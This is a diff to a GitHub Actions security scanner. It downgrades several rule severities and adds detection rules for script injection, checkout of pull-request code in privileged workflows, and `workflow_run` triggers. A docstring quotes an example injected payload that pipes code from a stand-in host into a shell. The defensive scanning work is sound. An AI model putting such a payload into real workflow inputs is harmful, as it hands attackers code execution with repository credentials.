@@ -14,6 +14,13 @@ Mapping to GitLab analogues (each row is the same threat in both worlds):
     GHA-DEP-001   Deploy job missing GitHub environment    (cf. DEP-001 / PIPE-004)
     GHA-SC-001    Dangerous shell pattern in `run:`        (cf. PIPE-003 / SC-001)
     GHA-SC-002    Action / reusable workflow not SHA-pinned (cf. SC-002)
+
+GHA-only rules for the event model (no GitLab analogue):
+
+    GHA-PIPE-002  `pull_request_target` trigger in use
+    GHA-PIPE-003  Script injection via attacker-controlled context
+    GHA-PIPE-004  Untrusted code checkout in a privileged workflow
+    GHA-PIPE-005  `workflow_run` trigger in use
 """
 from __future__ import annotations
 
@@ -255,7 +262,7 @@ def rule_gha_run_002(wf: Workflow) -> List[Finding]:
                         "(either via `--privileged` option or docker-in-docker). "
                         "Privileged containers can escape the runner sandbox."
                     ),
-                    severity=Severity.CRITICAL,
+                    severity=Severity.HIGH,
                     category=Category.RUNNER_SECURITY,
                     location=f"jobs.{job.id}.services.{svc_name}",
                     evidence=f"image: {image}, options: {options}".strip(", "),
@@ -279,7 +286,7 @@ def rule_gha_run_002(wf: Workflow) -> List[Finding]:
                         f"Job `{job.id}` invokes `docker run --privileged`, "
                         "granting the container full host access."
                     ),
-                    severity=Severity.CRITICAL,
+                    severity=Severity.HIGH,
                     category=Category.RUNNER_SECURITY,
                     location=job.id,
                     evidence=line.strip()[:200],
@@ -346,7 +353,7 @@ def rule_gha_dep_001(wf: Workflow) -> List[Finding]:
                 "deployment-branch protection rules attach to environments — "
                 "without one, none of those gates apply."
             ),
-            severity=Severity.CRITICAL,
+            severity=Severity.HIGH,
             category=Category.DEPLOYMENT_GOVERNANCE,
             location=f"jobs.{job.id}",
             evidence=f"job '{job.id}' has no environment",
@@ -390,7 +397,7 @@ def rule_gha_sc_001(wf: Workflow) -> List[Finding]:
                             "fetching remote content and executing it without "
                             "verification is a known supply-chain attack vector."
                         ),
-                        severity=Severity.CRITICAL,
+                        severity=Severity.HIGH,
                         category=Category.SUPPLY_CHAIN,
                         location=job.id,
                         evidence=line.strip()[:200],
@@ -485,8 +492,11 @@ def rule_gha_pipe_002(wf: Workflow) -> List[Finding]:
     RCE vector. GitHub itself has published guidance recommending this
     event be used "with extreme caution".
 
-    A scan that finds `pull_request_target` *and* no per-job `if:` filter
-    that locks the workflow to trusted contexts is reported as Critical.
+    The trigger on its own is reported as High: it needs review, but a
+    workflow that never touches PR-controlled code or data is not
+    exploitable as written. The exploitable patterns have their own
+    Critical rules: GHA-PIPE-004 (checks out the PR head) and
+    GHA-PIPE-003 (expands PR-controlled text into a script).
     """
     findings: List[Finding] = []
     compliance = ComplianceMapping(
@@ -518,7 +528,7 @@ def rule_gha_pipe_002(wf: Workflow) -> List[Finding]:
             ("Per-job `if:` guards detected — review carefully." if has_any_guard
              else "No per-job `if:` guards detected.")
         ),
-        severity=Severity.CRITICAL,
+        severity=Severity.HIGH,
         category=Category.PIPELINE_INTEGRITY,
         location="on.pull_request_target",
         evidence="on: contains pull_request_target",
@@ -631,7 +641,7 @@ def rule_gha_iam_006(wf: Workflow) -> List[Finding]:
                     "executes PR-author-derived code (build scripts, lockfile "
                     "installs, custom scripts) can read it."
                 ),
-                severity=Severity.CRITICAL,
+                severity=Severity.HIGH,
                 category=Category.IDENTITY_ACCESS,
                 location=f"jobs.{job.id}.steps[{i}]",
                 evidence=f"uses: {step.uses} (persist-credentials not false)",
@@ -751,7 +761,7 @@ def rule_gha_sc_003(wf: Workflow) -> List[Finding]:
                 "an upstream compromise can replace the callee's "
                 "implementation between runs and exfiltrate every secret."
             ),
-            severity=Severity.CRITICAL,
+            severity=Severity.HIGH,
             category=Category.SUPPLY_CHAIN,
             location=f"jobs.{job.id}",
             evidence=f"uses: {job.uses}, secrets: inherit",
@@ -768,12 +778,326 @@ def rule_gha_sc_003(wf: Workflow) -> List[Finding]:
 
 
 # ---------------------------------------------------------------------------
+# Shared helpers for the event-model rules
+# ---------------------------------------------------------------------------
+
+# `${{ ... }}` expression bodies. Non-greedy; expressions cannot nest.
+_EXPR_RE = re.compile(r"\$\{\{(.*?)\}\}", re.S)
+
+# Context paths whose value a person outside the repository controls.
+# Source: GitHub's "Understanding the risk of script injections" list of
+# untrusted inputs. Deliberately conservative: `inputs.*` and
+# `github.ref_name` need write access to set, so they are not listed.
+_UNTRUSTED_CONTEXT_RE = re.compile(
+    r"""
+      github\.head_ref
+    | github\.event\.(?:
+          issue\.(?:title|body)
+        | pull_request\.(?:title|body|head\.(?:ref|label)|head\.repo\.default_branch)
+        | comment\.body
+        | review\.body
+        | review_comment\.body
+        | discussion\.(?:title|body)
+        | pages(?:\.\*|\[\d+\])?\.page_name
+        | (?:commits(?:\.\*|\[\d+\])?|head_commit)\.(?:message|author\.(?:email|name))
+        | workflow_run\.(?:
+              head_branch
+            | display_title
+            | head_commit\.(?:message|author\.(?:email|name))
+            | head_repository\.description
+            | pull_requests(?:\.\*|\[\d+\])?\.head\.ref
+          )
+      )
+    """,
+    re.X | re.I,
+)
+
+# Triggers that hand the workflow a write token and/or secrets while the
+# event payload is written by an outsider. An injection here is a direct
+# path to the repository's credentials, so it is Critical. On other
+# triggers (for example a fork `pull_request`, which runs read-only and
+# without secrets) the same pattern is High.
+_PRIVILEGED_TRIGGERS = (
+    "issues", "issue_comment", "pull_request_target",
+    "discussion", "discussion_comment", "workflow_run",
+)
+
+
+def _normalise_expr(expr: str) -> str:
+    """Rewrite index syntax to dotted syntax so one regex covers both:
+    `github.event['issue']['title']` -> `github.event.issue.title`."""
+    return re.sub(r"\[\s*['\"]([^'\"\]]+)['\"]\s*\]", r".\1", expr)
+
+
+def _untrusted_contexts(text: str) -> List[str]:
+    """Every distinct attacker-controlled context path expanded inside a
+    `${{ }}` expression in `text`, in order of first appearance."""
+    seen: List[str] = []
+    for expr in _EXPR_RE.findall(text):
+        for match in _UNTRUSTED_CONTEXT_RE.finditer(_normalise_expr(expr)):
+            ctx = match.group(0).lower()
+            if ctx not in seen:
+                seen.append(ctx)
+    return seen
+
+
+# ---------------------------------------------------------------------------
+# GHA-PIPE-003: Script injection via attacker-controlled context
+# ---------------------------------------------------------------------------
+
+def rule_gha_pipe_003(wf: Workflow) -> List[Finding]:
+    """GHA-PIPE-003: an attacker-controlled context value is expanded
+    straight into a script.
+
+    `${{ }}` expressions are substituted into the script text *before* the
+    shell (or `actions/github-script`'s JavaScript) parses it. An issue
+    title such as `"; curl evil.sh | sh; "` therefore becomes code. This is
+    the most commonly exploited GitHub Actions weakness. Routing the value
+    through `env:` is safe, because the runner then passes it as data.
+    """
+    findings: List[Finding] = []
+    compliance = ComplianceMapping(
+        iso_27001=["A.14.2.5", "A.9.4.4"],
+        soc2=["CC6.1", "CC8.1"],
+        nist=["PR.IP-1", "PR.DS-6"],
+    )
+
+    privileged = [e for e in _PRIVILEGED_TRIGGERS if wf.has_event(e)]
+    severity = Severity.CRITICAL if privileged else Severity.HIGH
+    if privileged:
+        impact = (
+            f"This workflow runs on `{privileged[0]}`, where the payload is "
+            "written by an outsider and the job holds the repository's token "
+            "and secrets: injection here is remote code execution with those "
+            "credentials."
+        )
+    else:
+        impact = (
+            "On this workflow's triggers the job is normally read-only, so "
+            "the impact is code execution on the runner rather than direct "
+            "credential theft."
+        )
+
+    for job in wf.jobs:
+        for i, step in enumerate(job.steps):
+            sinks: List[tuple] = []
+            if isinstance(step.run, str):
+                sinks.append(("run", step.run))
+            if step.uses and step.uses.lower().startswith("actions/github-script"):
+                script = step.with_inputs.get("script")
+                if isinstance(script, str):
+                    sinks.append(("with.script", script))
+
+            for sink, body in sinks:
+                for ctx in _untrusted_contexts(body):
+                    findings.append(Finding(
+                        id=_finding_id("GHA-PIPE-003"),
+                        rule_id="GHA-PIPE-003",
+                        name="Script Injection via Untrusted Context",
+                        description=(
+                            f"Step {i} of job `{job.id}` expands `{ctx}` "
+                            f"directly into `{sink}`. The value is substituted "
+                            "into the script text before it is parsed, so "
+                            "whoever controls it controls the script. " + impact
+                        ),
+                        severity=severity,
+                        category=Category.PIPELINE_INTEGRITY,
+                        location=f"jobs.{job.id}.steps[{i}].{sink}",
+                        evidence=f"${{{{ {ctx} }}}} in {sink}",
+                        remediation=(
+                            "Pass the value through an environment variable and "
+                            "quote it, so the runner hands it over as data:\n"
+                            "  env:\n"
+                            f"    VALUE: ${{{{ {ctx} }}}}\n"
+                            "  run: echo \"$VALUE\"\n"
+                            "In `actions/github-script`, read it from "
+                            "`process.env.VALUE` or the `context` object instead "
+                            "of interpolating it into `script:`."
+                        ),
+                        compliance=compliance,
+                    ))
+
+    return findings
+
+
+# ---------------------------------------------------------------------------
+# GHA-PIPE-004: Untrusted code checkout in a privileged workflow
+# ---------------------------------------------------------------------------
+
+# `with.ref` / `with.repository` values that select the PR author's code.
+_UNTRUSTED_REF_RE = re.compile(
+    r"""
+      github\.head_ref
+    | github\.event\.pull_request\.head\.(?:sha|ref|repo\.full_name)
+    | github\.event\.pull_request\.number
+    | github\.event\.number
+    | github\.event\.workflow_run\.head_(?:sha|branch|repository\.full_name)
+    | refs/pull/
+    """,
+    re.X | re.I,
+)
+
+# Shell equivalents of the same thing.
+_UNTRUSTED_FETCH_RE = re.compile(
+    r"\bgh\s+pr\s+checkout\b|\bgit\s+(?:fetch|pull|checkout)\b[^\n]*\bpull/",
+    re.I,
+)
+
+
+def rule_gha_pipe_004(wf: Workflow) -> List[Finding]:
+    """GHA-PIPE-004: a `pull_request_target` or `workflow_run` workflow
+    checks out the pull request's own code.
+
+    Both triggers run in the base repository's context: write token,
+    secrets, and (for `pull_request_target`) no approval gate for forks.
+    Checking out the PR head puts the contributor's code on that runner.
+    Any later step that builds, installs or tests it runs that code with
+    the base repository's credentials. This is the "pwn request" pattern.
+    """
+    findings: List[Finding] = []
+    compliance = ComplianceMapping(
+        iso_27001=["A.9.4.4", "A.14.2.5"],
+        soc2=["CC6.1", "CC6.6"],
+        nist=["PR.AC-4", "PR.IP-1"],
+    )
+
+    triggers = [e for e in ("pull_request_target", "workflow_run") if wf.has_event(e)]
+    if not triggers:
+        return findings
+    trigger = triggers[0]
+
+    def emit(job: Job, index: int, evidence: str) -> None:
+        findings.append(Finding(
+            id=_finding_id("GHA-PIPE-004"),
+            rule_id="GHA-PIPE-004",
+            name="Untrusted Code Checkout in Privileged Workflow",
+            description=(
+                f"Step {index} of job `{job.id}` fetches the pull request's "
+                f"own code inside a `{trigger}` workflow. That trigger runs "
+                "with the base repository's token and secrets. Every later "
+                "step that builds, installs or tests the checked-out tree "
+                "executes contributor-controlled code with those credentials."
+            ),
+            severity=Severity.CRITICAL,
+            category=Category.PIPELINE_INTEGRITY,
+            location=f"jobs.{job.id}.steps[{index}]",
+            evidence=evidence[:200],
+            remediation=(
+                "Split the work in two. Build and test the PR in a "
+                "`pull_request` workflow (read-only token, no secrets), then "
+                "do the privileged part (comment, label, publish) in a "
+                "separate workflow that never checks out or runs the PR's "
+                "code. If the privileged workflow must read PR files, check "
+                "them out into a separate directory and treat them as data."
+            ),
+            compliance=compliance,
+        ))
+
+    for job in wf.jobs:
+        for i, step in enumerate(job.steps):
+            if step.uses and "actions/checkout" in step.uses.lower():
+                for key in ("ref", "repository"):
+                    value = step.with_inputs.get(key)
+                    if isinstance(value, str) and _UNTRUSTED_REF_RE.search(
+                        _normalise_expr(value)
+                    ):
+                        emit(job, i, f"uses: {step.uses}, {key}: {value}")
+                        break
+            elif isinstance(step.run, str):
+                for line in step.script_lines():
+                    if _UNTRUSTED_FETCH_RE.search(line):
+                        emit(job, i, line.strip())
+                        break
+
+    return findings
+
+
+# ---------------------------------------------------------------------------
+# GHA-PIPE-005: workflow_run trigger
+# ---------------------------------------------------------------------------
+
+_ARTIFACT_DOWNLOAD_RE = re.compile(r"download-artifact", re.I)
+_ARTIFACT_DOWNLOAD_CLI_RE = re.compile(r"\bgh\s+run\s+download\b", re.I)
+
+
+def rule_gha_pipe_005(wf: Workflow) -> List[Finding]:
+    """GHA-PIPE-005: workflow triggers on `workflow_run`.
+
+    A `workflow_run` workflow runs in the base repository with a write
+    token and secrets, after another workflow finishes. If the upstream
+    workflow can be started by a fork pull request, everything it produced
+    (artifacts, branch name, commit message) is attacker-controlled input
+    to this privileged one. Downloading and then using the upstream run's
+    artifacts is the usual way this goes wrong.
+    """
+    findings: List[Finding] = []
+    compliance = ComplianceMapping(
+        iso_27001=["A.9.4.4", "A.14.2.5"],
+        soc2=["CC6.1", "CC6.6"],
+        nist=["PR.AC-4", "PR.DS-6"],
+    )
+
+    if not wf.has_event("workflow_run"):
+        return findings
+
+    downloads: List[str] = []
+    for job in wf.jobs:
+        for i, step in enumerate(job.steps):
+            if step.uses and _ARTIFACT_DOWNLOAD_RE.search(step.uses):
+                downloads.append(f"jobs.{job.id}.steps[{i}]")
+            elif isinstance(step.run, str) and _ARTIFACT_DOWNLOAD_CLI_RE.search(step.run):
+                downloads.append(f"jobs.{job.id}.steps[{i}]")
+
+    if downloads:
+        detail = (
+            "This workflow also downloads artifacts from the triggering run "
+            f"({', '.join(downloads)}). Their contents are whatever the "
+            "upstream run produced, so treat them as untrusted: never "
+            "execute them, and validate anything read from them."
+        )
+        evidence = f"on: workflow_run; artifact download at {downloads[0]}"
+    else:
+        detail = "No artifact download from the triggering run was detected."
+        evidence = "on: contains workflow_run"
+
+    findings.append(Finding(
+        id=_finding_id("GHA-PIPE-005"),
+        rule_id="GHA-PIPE-005",
+        name="Privileged workflow_run Trigger",
+        description=(
+            "Workflow triggers on `workflow_run`, which runs in the base "
+            "repository with a write token and secrets once another workflow "
+            "completes. If that upstream workflow accepts fork pull requests, "
+            "its outputs are attacker-controlled input here. " + detail
+        ),
+        severity=Severity.HIGH,
+        category=Category.PIPELINE_INTEGRITY,
+        location="on.workflow_run",
+        evidence=evidence,
+        remediation=(
+            "Confirm the upstream workflow cannot be started from a fork, or "
+            "gate every job on `github.event.workflow_run.event != "
+            "'pull_request'` (or on `head_repository.full_name == "
+            "github.repository`). Treat downloaded artifacts as data: extract "
+            "to a scratch directory, validate the fields you read, and never "
+            "run files from them. Grant the job only the permissions it needs."
+        ),
+        compliance=compliance,
+    ))
+
+    return findings
+
+
+# ---------------------------------------------------------------------------
 # Registry
 # ---------------------------------------------------------------------------
 
 GHA_RULES: List[GHARuleFunc] = [
     rule_gha_pipe_001,
     rule_gha_pipe_002,
+    rule_gha_pipe_003,
+    rule_gha_pipe_004,
+    rule_gha_pipe_005,
     rule_gha_iam_001,
     rule_gha_iam_004,
     rule_gha_iam_005,
